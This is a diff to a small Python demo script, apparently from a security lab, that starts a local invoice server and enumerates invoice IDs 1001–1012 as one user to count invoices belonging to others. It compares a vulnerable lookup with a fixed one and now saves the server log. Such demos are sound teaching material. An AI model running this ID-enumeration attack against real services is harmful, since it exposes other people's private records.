@@ -20,11 +20,12 @@ def ask(port, invoice_id, token="token-sadia"):
 
 
 def attack(find, show=print):
-    server = app.make_server(find)
+    """Ask for twelve invoices in a row. Returns how many were someone else's, and the server's log."""
+    log, stolen = [], 0
+    server = app.make_server(find, log)
     threading.Thread(target=server.serve_forever, daemon=True).start()
-    stolen = 0
     try:
-        for invoice_id in (1001, 1002, 1003):
+        for invoice_id in range(1001, 1013):
             status, data = ask(server.server_port, invoice_id)
             show(f"{invoice_id} -> {status} {json.dumps(data)}")
             stolen += status == 200 and data["customer"] != "sadia"
@@ -32,11 +33,14 @@ def attack(find, show=print):
         server.shutdown()
         server.server_close()
     show(f"Read {stolen} invoices that belong to someone else")
-    return stolen
+    return stolen, log
 
 
 if __name__ == "__main__":
     versions = {"vulnerable": app.find_vulnerable, "fixed": app.find_fixed}
     if len(sys.argv) != 2 or sys.argv[1] not in versions:
         raise SystemExit("Use: python3 attack.py vulnerable   or   python3 attack.py fixed")
-    attack(versions[sys.argv[1]])
+    _, access_log = attack(versions[sys.argv[1]])
+    with open("access.log", "w") as f:
+        f.write("\n".join(access_log) + "\n")
+    print("The server's log is in access.log")
